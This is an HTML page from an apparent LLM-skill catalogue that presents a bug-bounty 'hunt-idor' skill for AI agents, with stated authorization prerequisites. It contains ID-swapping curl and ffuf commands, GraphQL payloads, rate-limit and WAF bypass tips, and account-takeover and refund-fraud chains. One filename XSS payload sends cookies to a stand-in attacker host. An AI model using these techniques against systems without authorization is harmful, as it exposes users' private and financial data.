@@ -1,0 +1,308 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunting skill for idor vulnerabilities. Built from 26 public bug bounty reports. Use when hunting idor on any target.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Get User A&#x27;s resource ID while authenticated as A · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Get User A&#x27;s resource ID while authenticated as A</h1>
+<p class="lede">Hunting skill for idor vulnerabilities. Built from 26 public bug bounty reports. Use when hunting idor on any target.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-idor-668375917d/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-idor-668375917d-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-idor/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-idor/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><p>Use when the target has any endpoint that references user-owned resources by ID — API paths with user/order/invoice/message IDs, GraphQL queries with id arguments, file download endpoints, or any multi-tenant SaaS feature. IDOR is one of the most common and highest-paying vulnerabilities because it directly exposes other users&#x27; data without authentication bypass. Every feature that displays or acts on a resource by identifier is a candidate. Highest-value targets: financial documents/billing APIs, private repositories, user messages, account management endpoints, and cross-tenant business/org administration features.</p><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>ffuf</code>, <code>python3</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Get User A&#x27;s resource ID while authenticated as A
+curl --max-time 30 --connect-timeout 10 -s -H &quot;Cookie: session=USER_A_SESSION&quot; \
+  https://target.com/api/v1/invoices/12345
+
+# Replay with User B&#x27;s session
+curl --max-time 30 --connect-timeout 10 -s -H &quot;Cookie: session=USER_B_SESSION&quot; \
+  https://target.com/api/v1/invoices/12345
+
+# Success = 200 OK with User A&#x27;s data</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><p><strong>Why IDOR pays big:</strong></p><ul><li>Direct access to other users&#x27; data without authentication bypass — clear, demonstrable impact</li><li>Chains easily with privilege escalation, financial fraud, and account takeover</li><li>Affects virtually every application with user-owned resources</li></ul><p><strong>Highest-value asset types (by payout potential):</strong></p><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Asset Type</th><th scope="col" style="text-align:left">Why It Pays</th></tr></thead><tbody><tr><td style="text-align:left">Financial documents / billing APIs</td><td style="text-align:left">PII + financial data exposure (Shopify, Uber, PayPal)</td></tr><tr><td style="text-align:left">Private repositories / source code</td><td style="text-align:left">IP theft, critical data loss (GitHub)</td></tr><tr><td style="text-align:left">User messages / DMs</td><td style="text-align:left">Privacy violation at scale (Reddit)</td></tr><tr><td style="text-align:left">Account management endpoints</td><td style="text-align:left">User addition, deletion, privilege escalation (PayPal, Mozilla)</td></tr><tr><td style="text-align:left">Business/org administration</td><td style="text-align:left">Cross-tenant escalation, employee PII (Uber)</td></tr><tr><td style="text-align:left">Content moderation/admin actions</td><td style="text-align:left">Operational sabotage (Reddit mod logs)</td></tr></tbody></table></div><p><strong>Programs that pay most for IDOR:</strong></p><ul><li>Platforms with multi-tenancy (SaaS, B2Btools)</li><li>Fintech and payment processors</li><li>Social platforms with private content</li><li>Developertools with org/repo isolation</li></ul><hr><h4>Attack Surface Signals</h4><p><strong>URL patterns that scream IDOR:</strong></p><pre><code>/api/v1/users/{id}/
+/api/v*/orders/{order_id}
+/invoices/download?id=
+/reports/{uuid}/
+/messages/{thread_id}
+/admin/orgs/{org_id}/members
+/migration/{migration_id}/files
+/graphql (query params with IDs)
+/api/business/{business_id}/
+/vouchers/{voucher_id}/policy</code></pre><p><strong>Response header signals:</strong></p><ul><li><code>Content-Type: application/json</code> on endpoints accepting raw IDs</li><li>No <code>X-Frame-Options</code> or CORS misconfigs paired with ID params</li><li><code>Authorization: Bearer</code> tokens that are user-scoped but hit org-level resources</li></ul><p><strong>JavaScript source patterns:</strong></p><pre><code class="language-javascript">// Look for hardcoded or interpolated IDs in JS
+fetch(`/api/v1/users/${userId}/profile`)
+axios.get(&#x27;/invoices/&#x27; + invoiceId)
+graphql query { billingDocument(id: $docId) }
+// Redux/state stores exposing foreign IDs
+state.currentUser.organizationId</code></pre><p><strong>Tech stack signals:</strong></p><ul><li>GraphQL endpoints (query-based IDORs are often missed)</li><li>REST APIs with sequential integer IDs (most vulnerable)</li><li>UUIDs that are predictable or leaked in other responses</li><li>Multi-tenant SaaS apps with <code>org_id</code>, <code>account_id</code>, <code>business_id</code> params</li><li>Mobile apps (Burp the APK — mobile APIs often skip authorization checks)</li></ul><hr><h4>Step-by-Step Hunting Methodology</h4><ol><li><strong>Map all object references in the application</strong><ul><li>Browse every feature authenticated as User A</li><li>Capture all requests in Burp Suite</li><li>Filter for requests containing: <code>id=</code>, <code>_id=</code>, <code>uuid=</code>, <code>/v1/{noun}/{id}</code>, query params with numeric/UUID values</li></ul></li><li><strong>Enumerate ID types</strong><ul><li>Sequential integers → enumerate ±1, ±100</li><li>UUIDs → check if they appear in other responses or JS files</li><li>Hashed IDs → check if leaked in public endpoints, metadata, or GraphQL introspection</li></ul></li><li><strong>Create two separate accounts (same privilege level)</strong><ul><li>User A: resource owner</li><li>User B: attacker account</li><li>Log all IDs belonging to User A while authenticated as User A</li></ul></li><li><strong>Replay User A&#x27;s resource IDs as User B</strong><ul><li>Replace session cookie/token with User B&#x27;s credentials</li><li>Send identical requests referencing User A&#x27;s object IDs</li><li>Test ALL HTTP verbs: GET, POST, PUT, PATCH, DELETE on each endpoint</li></ul></li><li><strong>Test cross-tenant/cross-org scenarios</strong><ul><li>Create accounts in separate organizations/businesses</li><li>Test if Org B&#x27;s session can reference Org A&#x27;s IDs</li><li>Pay special attention to admin/management endpoints</li></ul></li><li><strong>Test GraphQL specifically</strong><ul><li>Run introspection: <code>{ __schema { queryType { fields { name } } } }</code></li><li>For every query/mutation taking an <code>id</code> argument, substitute another user&#x27;s ID</li><li>Test both queries (read) and mutations (write/delete)</li></ul></li><li><strong>Test write/destructive operations, not just reads</strong><ul><li>Can User B DELETE User A&#x27;s resources?</li><li>Can User B MODIFY User A&#x27;s content?</li><li>Can User B ADD themselves to User A&#x27;s account?</li></ul></li><li><strong>Chain IDORs together</strong><ul><li>Use one IDOR&#x27;s leaked data (org IDs, user IDs) to fuel the next</li><li>IDOR → leaked ID → second IDOR → privilege escalation</li></ul></li><li><strong>Test state-changing edge cases</strong><ul><li>Expired tokens/invites that can still be accepted</li><li>Race conditions on resource IDs</li><li>Indirect references: <code>?sort=id</code> or <code>?filter[user_id]=</code></li></ul></li><li><strong>Document the exact differential</strong><ul><li>Confirm User B has NO legitimate access to User A&#x27;s resource</li><li>Screenshot/log the 200 OK vs expected 403/404</li></ul></li></ol><hr><h4>Payload &amp; Detection Patterns</h4><p><strong>Basic IDOR test with curl (swap cookie/token):</strong></p><pre><code class="language-bash"># Get User A&#x27;s resource ID while authenticated as A
+curl --max-time 30 --connect-timeout 10 -s -H &quot;Cookie: session=USER_A_SESSION&quot; \
+  https://target.com/api/v1/invoices/12345
+
+# Replay with User B&#x27;s session
+curl --max-time 30 --connect-timeout 10 -s -H &quot;Cookie: session=USER_B_SESSION&quot; \
+  https://target.com/api/v1/invoices/12345
+
+# Success = 200 OK with User A&#x27;s data</code></pre><p><strong>GraphQL IDOR test:</strong></p><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -s -X POST https://target.com/graphql \
+  -H &quot;Authorization: Bearer USER_B_TOKEN&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;query&quot;:&quot;{ billingDocument(id: \&quot;USER_A_DOC_ID\&quot;) { id amount pdfUrl } }&quot;}&#x27;</code></pre><p><strong>Enumerate sequential IDs with ffuf:</strong></p><pre><code class="language-bash">ffuf -u &quot;https://target.com/api/v1/orders/FUZZ&quot; \
+  -w ids.txt \
+  -H &quot;Authorization: Bearer USER_B_TOKEN&quot; \
+  -mc 200 \
+  -o idor_results.json</code></pre><p><strong>Generate sequential ID wordlist:</strong></p><pre><code class="language-python"># Generate IDs around a known value
+known_id = 48291
+with open(&quot;ids.txt&quot;, &quot;w&quot;) as f:
+    for i in range(known_id - 500, known_id + 500):
+        f.write(str(i) + &quot;\n&quot;)</code></pre><p><strong>Burp Intruder payload for IDOR scanning:</strong></p><pre><code>GET /api/messages/§12345§ HTTP/1.1
+Host: target.com
+Authorization: Bearer USER_B_TOKEN
+
+# Mark §12345§ as injection point
+# Use numeric sequential payload: 12000-13000
+# Filter responses by length difference or status 200</code></pre><p><strong>JavaScript scraping for leaked IDs:</strong></p><pre><code class="language-bash"># Find IDs in JS bundles
+curl --max-time 30 --connect-timeout 10 -s https://target.com/static/app.js | grep -Eo &#x27;&quot;id&quot;:&quot;[a-f0-9-]{36}&quot;&#x27; | sort -u
+
+# Find object references in API responses
+curl --max-time 30 --connect-timeout 10 -s -H &quot;Cookie: session=USER_A&quot; \
+  https://target.com/api/v1/dashboard | python3 -m json.tool | grep -i &quot;_id&quot;</code></pre><p><strong>Grep patterns for source code review:</strong></p><pre><code class="language-bash"># Missing authorization checks in common frameworks
+grep -r &quot;findById\|findOne\|getById&quot; --include=&quot;*.js&quot; .
+grep -r &quot;params\[:id\]\|params\[&#x27;id&#x27;\]&quot; --include=&quot;*.rb&quot; .
+grep -r &quot;request\.args\.get\(&#x27;id&#x27;\)&quot; --include=&quot;*.py&quot; .
+
+# Look for direct ORM queries without user scoping
+grep -r &quot;Model\.find(params&quot; --include=&quot;*.js&quot; .
+# vs secure pattern: Model.find({ id: params.id, userId: req.user.id })</code></pre><p><strong>IDOR via HTTP method tampering:</strong></p><pre><code class="language-bash"># Try undocumented methods
+for method in GET POST PUT PATCH DELETE OPTIONS HEAD; do
+  echo &quot;=== $method ===&quot;
+  curl --max-time 30 --connect-timeout 10 -s -X $method \
+    -H &quot;Authorization: Bearer USER_B_TOKEN&quot; \
+    https://target.com/api/v1/users/USER_A_ID/profile
+done</code></pre><hr><h4>Common Root Causes</h4><ol><li><strong>Missing ownership check in ORM queries</strong><br>```javascript<br>// VULNERABLE: fetches any record<br>const invoice = await Invoice.findById(req.params.id);</li></ol><p>// SECURE: scopes to authenticated user const invoice = await Invoice.findOne({ _id: req.params.id, userId: req.user.id });</p><pre><code>
+2. **Authorization at the route level, not object level**
+   - Developer checks &quot;is user logged in?&quot; but not &quot;does this user own this object?&quot;
+   - Middleware confirms authentication; individual handlers skip ownership validation
+
+3. **Trusting client-supplied IDs in request bodies**
+   - Mobile apps or SPAs send `org_id` in POST body; server uses it directly without verifying caller belongs to that org
+
+4. **GraphQL resolvers without field-level authorization**
+   - Query resolvers fetch by ID from database without checking if the requesting user has permission
+   - Especially common when resolvers are auto-generated from schema
+
+5. **Inconsistent authorization across HTTP verbs**
+   - GET endpoint is protected; POST/DELETE on same resource path is not
+   - Common in APIs built incrementally by different developers
+
+6. **Indirect references exposed via related objects**
+   - Object A (accessible) contains a reference to Object B (should be private)
+   - Developer only protects direct access to B, not indirect references through A
+
+7. **Race conditions and state-based IDORs**
+   - Authorization checked at creation time, not at access time
+   - Invites/tokens remain valid after the granting permission is revoked
+
+8. **Multi-tenant isolation failures**
+   - Developers implement per-user access control but forget cross-org boundaries
+   - `user_id` check present; `org_id` / `tenant_id` check absent
+
+---
+
+## Bypass Techniques
+
+**Defense: UUIDs instead of sequential integers**
+- Bypass: UUIDs often leak in other API responses, notification emails, webhooks, GraphQL queries, or JS source
+- Technique: Harvest UUIDs from accessible endpoints, then replay against restricted ones
+
+**Defense: Indirect/hashed object references**
+- Bypass: Decode the hash (often base64 or simple obfuscation), or find the original ID in another response
+- Technique: `echo &quot;dXNlcl8xMjM0NQ==&quot; | base64 -d` → `user_12345`
+
+**Defense: Short-lived tokens per resource**
+- Bypass: Tokens sometimes reusable across users if server only validates token format, not binding
+- Technique: Use your own token to access another user&#x27;s resource ID
+
+**Defense: Rate limiting on enumeration**
+- Bypass: Slow enumeration (1 req/5s), use distributed IPs, or exploit non-enumeration IDORs (you already know the target&#x27;s ID from another leak)
+
+**Defense: Checking `user_id` in WHERE clause**
+- Bypass: Check if the same endpoint exists at a different API version (`/v1/` vs `/v2/`) — authorization logic is often version-specific
+- Technique: Check JS bundles for older API version calls
+
+**Defense: CORS restrictions**
+- Bypass: IDOR doesn&#x27;t require cross-origin exploitation — you&#x27;re testing API endpoints directly with your own session
+
+**Defense: &quot;Opaque&quot; references via server-side sessions**
+- Bypass: Look for any endpoint that *returns* the internal ID, then use it elsewhere; APIs often expose IDs in `Location` headers, error messages, or metadata
+
+**Defense: Parameter filtering/WAF on common patterns**
+- Bypass: Try nested JSON `{&quot;data&quot;: {&quot;id&quot;: &quot;VICTIM_ID&quot;}}`, HTTP parameter pollution `?id=own_id&amp;id=victim_id`, or parameter name variations `user_id`, `userId`, `uid`, `account`
+
+---
+
+## Gate 0 Validation
+
+Before writing the report, answer all three:
+
+1. **What can the attacker DO right now?**
+   Be specific: &quot;Attacker with a valid account can send a GET request to `/api/v1/invoices/{victim_invoice_id}` and receive the victim&#x27;s full billing document including name, address, and payment amount — without any relationship to that account.&quot;
+
+2. **What does the victim LOSE?**
+   Map to CIA triad: confidentiality (data exposed), integrity (data modified), or availability (data deleted). &quot;Victim loses confidentiality of private financial records&quot; or &quot;Victim&#x27;s content is deleted by a third party&quot; — vague answers fail.
+
+3. **Can it be reproduced in 10 minutes from scratch?**
+   - Two fresh accounts created ✓
+   - Exact HTTP request documented with victim&#x27;s ID ✓
+   - 200 OK response showing victim&#x27;s data (or confirmed state change) ✓
+   - No reliance on pre-existing state or timing ✓
+
+   If you can&#x27;t demo it reproducibly, do not file the report.
+
+---
+
+## Real Impact Examples
+
+**Scenario 1: Financial Data Exposure + Cross-Account Billing Fraud (Uber-style)**
+An attacker discovers two related IDORs: one allows reading any organization&#x27;s voucher policy configuration (exposing org IDs, employee email lists, and payment methods), and a second allows modifying voucher policies using those leaked IDs. Chained together, this enables the attacker to redirect charges to an arbitrary business account, expose employee PII across organizations, and take over invitation links — all without any elevated privileges beyond a basic user account. Impact: financial fraud + mass PII exposure across the B2B platform.
+
+**Scenario 2: Private Repository Read via IDOR on Migration Endpoint (GitHub-style)**
+A migration feature allows users to upload files to a migration job. The `migration_id` parameter is not validated against the authenticated user&#x27;s ownership. An attacker creates their own migration, observes the ID format, and substitutes another user&#x27;s private migration ID — gaining read access to source code files from private repositories they have no access to. Impact: complete confidentiality bypass for private intellectual property.
+
+**Scenario 3: Account Takeover Chain via Message IDOR (Reddit-style)**
+An attacker accesses another user&#x27;s private message threads by substituting their `thread_id` in a messaging API endpoint. The response includes message content, metadata, and — critically — session or verification tokens sent via internal messages. The attacker leverages the token found in the messages to perform account recovery steps, escalating a read-only IDOR into full account takeover. Impact: complete account compromise of targeted users at scale.
+
+---
+
+## Chains &amp; Compositions (Senior Hunting)
+
+Standalone IDOR gets paid at Low-Medium for cross-tenant *read*. The real money is in chaining IDOR to a *state-change* primitive that doesn&#x27;t normally permit cross-tenant action — turning &quot;I can see victim&#x27;s data&quot; into &quot;I own victim&#x27;s account&quot;. The six chains below are the highest-paying IDOR compositions on modern bug-bounty programs.
+
+### Chain 1 — IDOR on `/api/users/{id}/email` + Missing Re-Auth → Password Reset → ATO
+
+- **A.** Confirm IDOR on the email-change endpoint — request `PUT /api/users/{victim_id}/email {&quot;email&quot;:&quot;attacker@evil&quot;}` from attacker&#x27;s session; server changes the victim&#x27;s email without ownership check.
+- **B.** Hit the password-reset flow on the victim&#x27;s account — server emails reset link to the **new** email (attacker&#x27;s).
+- **C.** Open reset link, set new password, log in as victim.
+- **Impact:** Silent ATO — victim sees no email change notification because the change happens via API not via the user-facing &quot;change email&quot; UI which has its own audit log.
+- **Real shape:** Classic ATO pattern across many SaaS bug-bounty disclosures 2018-2024. Cross-refs `hunt-ato` Path 2 (email change without re-auth).
+
+### Chain 2 — IDOR on File-Download + Filename-Controlled `Content-Disposition` → Reflected-XSS-Via-Download → Session Theft
+
+- **A.** IDOR on `/api/files/{id}/download` returns any user&#x27;s file given the ID.
+- **B.** The download endpoint sets `Content-Disposition: attachment; filename=&quot;&lt;user-supplied-filename&gt;&quot;` without sanitising newlines or quotes — attacker uploads a file with filename `&quot;; &lt;script&gt;fetch(&#x27;https://attacker/x?c=&#x27;+document.cookie)&lt;/script&gt;; foo.txt`.
+- **C.** Victim navigates to download → browser interprets the injected script in the response header context as HTML → JS runs same-origin → cookie/token exfil.
+- **Impact:** ATO via IDOR + filename-controlled response header — neither primitive alone is critical; the chain is.
+- **Real shape:** Multiple disclosed cases involving Office 365 SharePoint download endpoints, GitLab attachment downloads, SaaS export endpoints. Pairs with `hunt-xss` Chain 1 (response-header XSS class).
+
+### Chain 3 — IDOR via GraphQL `node(id:)` GID + Relay Relation Traversal → Cross-Tenant Mass Data Extraction
+
+- **A.** Target uses GraphQL with Relay-style global IDs (`gid://shopify/Customer/&lt;n&gt;` or base64-encoded `type:id` patterns).
+- **B.** `node(id:&quot;&lt;victim_gid&gt;&quot;) { ... on Customer { email orders { totalPrice paymentMethods { cardLast4 } } } }` — the top-level `node()` resolver auths the requester, but nested relations don&#x27;t re-check ownership against the resolved Customer.
+- **C.** Iterate IDs (decoding base64 to extract numeric, incrementing) to exfil emails, order totals, payment methods across the entire customer base.
+- **Impact:** Mass cross-tenant PII / financial data extraction. Single bug, full database.
+- **Real shape:** Shopify Billing IDOR H1 #2207248 ($5,000); HackerOne PolicyPageAssetGroup IDOR H1 #1618347 ($25,000). Cross-refs `hunt-graphql` Disclosed Report Citation #5 and #2.
+
+### Chain 4 — IDOR on `/api/teams/{id}/members` + Mass-Assignment in Body → Role Escalation on Victim Team
+
+- **A.** Standard horizontal IDOR — `POST /api/teams/{victim_team_id}/members {&quot;email&quot;:&quot;attacker@evil&quot;}` adds attacker as a normal member without ownership check.
+- **B.** The body accepts additional fields the API didn&#x27;t filter: `{&quot;email&quot;:&quot;attacker@evil&quot;, &quot;role&quot;:&quot;OWNER&quot;, &quot;permissions&quot;:[&quot;*&quot;]}` — mass assignment leaks into the role field.
+- **C.** Attacker is added to the victim team as OWNER. Now has full admin access to the victim team&#x27;s resources and can remove the real owners.
+- **Impact:** Cross-tenant privilege escalation via IDOR + mass assignment. The single most efficient takeover chain on SaaS team-management APIs.
+- **Real shape:** Shopify undocumented `fileCopy` mutation H1 #981472 (2020, $2,000); Stripe `UpdateAtlasApplicationPerson` cross-tenant mutation H1 #1066203 (2020). Cross-refs `hunt-graphql` Disclosed Report Citation #7 and #8; pairs with `hunt-api-misconfig` Mass Assignment section.
+
+### Chain 5 — Soft-Delete IDOR + Post-Removal Token Validity → Persistent Cross-Tenant Access
+
+- **A.** Identify the &quot;remove member&quot; endpoint that flips an `active=false` flag but doesn&#x27;t invalidate the session/PAT.
+- **B.** Log in as the to-be-removed user; capture session cookie or PAT.
+- **C.** Have the org admin remove the user via the normal flow. Wait. Re-issue API calls using the captured token — IDOR is now *temporal* (the user no longer has permission per the policy table, but the cached auth context still passes).
+- **Impact:** Weeks of post-termination cross-tenant access; GDPR/CCPA breach exposure; potential extortion leverage.
+- **Real shape:** Shopify removed-staff persistence class (2022). Cross-refs `hunt-misc` Chain 1 — same root cause shape, different starting primitive.
+
+### Chain 6 — Double-IDOR (`/users/{id}/orders → /orders/{order_id}/refund`) → Financial Impact on Victim Merchant
+
+- **A.** First IDOR: `GET /api/users/{victim_id}/orders` returns the victim&#x27;s order list without ownership check — yields legitimate `order_id` values.
+- **B.** Second IDOR: `POST /api/orders/{order_id}/refund` issues refunds without checking that the requester owns the merchant/order.
+- **C.** Trigger refund on each of the victim merchant&#x27;s recent orders. Money moves from merchant to customer (who is also attacker-controlled).
+- **Impact:** Direct financial loss to the victim merchant. Mass-exploitable across the platform&#x27;s merchant base.
+- **Real shape:** Multiple disclosed e-commerce platform IDOR chains 2019-2023. Cross-refs `hunt-business-logic` Chain (financial impact via state-machine confusion).
+
+### Operator-level pattern
+
+When you confirm a read-IDOR at A, immediately ask: *what state-change accepts the same ID and might also be IDOR&#x27;d?* The chain is usually one of: (1) password reset / email change at terminal step → ATO; (2) refund / withdraw / transfer → financial; (3) role-change / membership-add → privilege escalation. If your read-IDOR doesn&#x27;t compose to one of those, the standalone payout is what you get. Hunt for both halves — the second is often easier to find because it shares the same auth bug class as the first.
+
+Cross-references:
+- `hunt-ato` — Chain 1, 5
+- `hunt-xss` — Chain 2
+- `hunt-graphql` — Chains 3, 4
+- `hunt-misc` — Chain 5
+- `hunt-business-logic` — Chain 6
+
+---
+
+## Pitfalls
+- **UUID-based IDOR** — UUIDs are not guessable, so reading a known UUID from another user is IDOR only if the UUID itself was leaked. Document the leak source.
+- **Read-only IDOR without sensitive data** — accessing another user&#x27;s public profile via IDOR is Low. Need PII, credentials, or private data.
+- **Self-IDOR** — accessing your own data with another identifier you own is not IDOR. Need cross-account access.
+- **IDOR on public resources** — if the resource is intentionally public (no auth check by design), there&#x27;s no IDOR. Verify auth was expected.
+- **POST/PUT IDOR without CSRF** — write IDOR needs a CSRF vector or the attacker needs the victim&#x27;s session. Distinguish standalone vs chained exploitability.
+
+---
+
+## Verification
+
+- Every promoted finding states the expected behavior, the observed response, and the negative control that rules out a false positive.
+- Impact is demonstrated with the minimum state change necessary; a status code, banner, or scanner label alone is not a finding.
+- Requests, responses, UTC timestamps, and tool versions are recorded beneath `${OUTPUT_DIR:-./output}` so a reviewer can reproduce the claim.
+
+---
+
+## Related Skills &amp; Chains
+
+- **`hunt-auth-bypass`** — Object-level authorization failure plus route-level auth absence is the canonical IDOR-amplifier. Chain primitive: missing `req.user.id` scoping in ORM query + missing middleware on legacy `/v1/` route = unauthenticated cross-tenant data read via direct ID substitution → bulk PII dump without any session at all.
+- **`hunt-ato`** — Profile-edit IDOR is the most direct path from &quot;read someone&#x27;s data&quot; to &quot;own their account.&quot; Chain primitive: `PATCH /api/users/{victim_uid}` accepts attacker&#x27;s session + victim UID → set `email=attacker@evil.com` → trigger password reset → reset link arrives at attacker → full ATO without ever knowing victim credentials.
+- **`hunt-graphql`** — GraphQL resolvers without field-level authorization are IDOR-by-default; introspection hands you the schema. Chain primitive: `__schema` introspection → enumerate every mutation accepting `id:` argument → substitute victim IDs across `updateUser`, `deleteOrg`, `transferBilling` mutations → mass IDOR fan-out from one introspection query.
+- **`security-arsenal`** — Pull the IDOR Bypass Tables section for HTTP-parameter-pollution payloads (`?id=own&amp;id=victim`), nested-JSON wrappers (`{&quot;data&quot;:{&quot;id&quot;:&quot;VICTIM&quot;}}`), and parameter-name variations (`uid`/`userId`/`user_id`/`account`) when the first direct substitution returns 403.
+- **`triage-validation`** — Run the Pre-Severity Gate before claiming Critical on an IDOR that returns 200 but doesn&#x27;t actually leak data (empty array, redacted fields, &quot;access denied&quot; in body with 200 status). The 200-but-no-data IDOR is the #1 N/A driver on H1/Bugcrowd.
+
+### Phase X — Cross-Channel IDOR
+
+GraphQL IDOR: `mutation { updateUser(id: VICTIM_ID) { success } }` — same action via different transport may skip REST middleware.
+WebSocket IDOR: actions sent over WS may bypass REST authorization entirely.
+Cache key confusion: CDN caches user-specific responses under shared key → cross-user data leak.</code></pre></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-idor">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-idor</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 ebabaa40ab26e90c4f26190282476efb42961cd658d32bb85586dadb1815d353</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
